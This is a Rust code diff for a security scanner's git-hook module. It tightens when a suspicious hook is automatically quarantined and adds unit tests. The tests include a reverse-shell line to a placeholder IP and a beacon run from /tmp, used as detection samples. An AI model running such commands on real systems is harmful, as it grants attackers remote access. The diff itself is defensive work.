@@ -173,6 +173,20 @@ fn analyse_hook(content: &[u8], path: &Path) -> HookVerdict {
     }
 }
 
+/// Whether a hook carries strong enough evidence to quarantine automatically:
+/// a binary hook (no shebang), a strong shared pattern, or a command run from
+/// a volatile directory.
+fn hook_is_removable(content: &[u8]) -> bool {
+    if !content.starts_with(b"#!") {
+        return true;
+    }
+    let text = String::from_utf8_lossy(content);
+    text.lines().any(|line| {
+        crate::core::scan::has_strong_reason(&crate::core::scan::suspicious_matches(line))
+            || crate::core::scan::executes_from_volatile_dir(line, &|_| false)
+    })
+}
+
 // ── Entry point ───────────────────────────────────────────────────────────────
 
 /// Scan all git repositories for malicious hooks.
@@ -228,17 +242,32 @@ pub fn run(ctx: &DefenderContext) -> Result {
                     HookVerdict::Suspicious { severity, reason } => {
                         ctx.log_evidence_file(&hook_path);
 
-                        let should_remove = matches!(severity, Severity::Critical | Severity::High);
-                        if should_remove {
-                            ctx.remove_path_logged(&hook_path);
-                        }
+                        // Same policy as every other remediating module: only
+                        // strong evidence removes anything. `exec`, `curl` or
+                        // `base64` alone are routine in pre-commit / husky hooks.
+                        let should_remove = hook_is_removable(&content);
+                        let removed = should_remove && ctx.remove_path_logged(&hook_path);
 
                         ctx.emit(
                             Finding::new(severity, "git_hooks", reason.clone(), reason)
                                 .with_path(hook_path.clone())
+                                .with_context("removed", removed.to_string())
                                 .with_verdict(
-                                    Verdict::Remove,
-                                    "Malicious git hooks execute on every matching git operation. Remove the hook file to disable the trigger.",
+                                    if should_remove {
+                                        Verdict::Remove
+                                    } else {
+                                        Verdict::Investigate
+                                    },
+                                    if removed {
+                                        "Hook moved to quarantine: it matched a strong indicator \
+                                         (reverse shell, pipe-to-shell, execution from /tmp)."
+                                    } else if should_remove {
+                                        "Hook matched a strong indicator but could not be \
+                                         quarantined — remove it by hand."
+                                    } else {
+                                        "Only weak patterns matched, which legitimate hooks use \
+                                         too. Review the hook and remove it if unexpected."
+                                    },
                                 ),
                         );
                     }
@@ -248,4 +277,21 @@ pub fn run(ctx: &DefenderContext) -> Result {
     }
 
     Ok(())
+}
+
+#[cfg(test)]
+mod removal_policy_tests {
+    use super::hook_is_removable;
+
+    #[test]
+    fn routine_hook_helpers_are_not_quarantined() {
+        let precommit = b"#!/usr/bin/env bash\nexec pre-commit run --hook-stage commit \"$@\"\n";
+        assert!(!hook_is_removable(precommit));
+        let husky = b"#!/bin/sh\n. \"$(dirname \"$0\")/_/husky.sh\"\nnpx lint-staged\n";
+        assert!(!hook_is_removable(husky));
+        assert!(hook_is_removable(
+            b"#!/bin/sh\nbash -i >& /dev/tcp/1.2.3.4/9 0>&1\n"
+        ));
+        assert!(hook_is_removable(b"#!/bin/sh\n/tmp/.x/beacon &\n"));
+    }
 }
